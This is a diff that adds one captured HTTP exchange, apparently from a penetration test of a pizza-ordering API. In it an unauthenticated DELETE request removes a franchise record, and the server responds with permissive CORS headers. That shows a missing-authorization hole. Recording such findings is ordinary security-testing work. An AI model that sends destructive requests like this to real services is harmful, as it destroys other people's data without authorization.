@@ -1,0 +1,17 @@
+HttpRequestResponse{httpRequest=DELETE /api/franchise/2 HTTP/1.1
+Host: pizza-service.smhulme.click
+User-Agent: pentest
+Connection: close
+
+, httpResponse=HTTP/2 200 OK
+Date: Tue, 08 Dec 2026 02:24:52 GMT
+Content-Type: application/json; charset=utf-8
+Content-Length: 31
+X-Powered-By: Express
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Methods: GET, POST, PUT, DELETE
+Access-Control-Allow-Headers: Content-Type, Authorization
+Access-Control-Allow-Credentials: true
+Etag: W/"1f-j4sx2ZgymSP6DVkALNlHcxaWexU"
+
+{"message":"franchise deleted"}, messageAnnotations=Annotations{comment='', highlightColor=NONE}}
